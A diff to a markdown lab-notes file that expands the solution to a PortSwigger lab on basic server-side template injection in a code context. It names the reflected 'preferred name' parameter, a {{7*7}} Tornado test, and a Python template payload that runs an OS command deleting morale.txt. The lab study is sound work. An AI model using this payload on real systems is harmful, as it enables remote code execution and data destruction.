@@ -20,12 +20,21 @@
 <details>
 <summary>
 
-### Practitioner [lab]():<br>
+### Practitioner [lab](https://portswigger.net/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-basic-code-context):<br>Basic server-side template injection (code context)
 
 </summary>
 
 - Solution
 
-    1. {{__import__('os').popen('rm morale.txt').read()}}
+    1. Use *"preferred name"* functionality.
+    2. Notice whatever is set it's reflected at; `https://uuid.web-security-academy.net/post?postId=<postnumber>`.
+    3. Change `POST` request to test for SSTI [Tornado](https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection#tornado-python) syntax.
+        ```
+        blog-post-author-display: {{7*7}}
+        ```
+    4. RCE to delete `morale.txt`.
+        ```
+        {{__import__('os').popen('rm morale.txt').read()}}
+        ```
 
 </details>
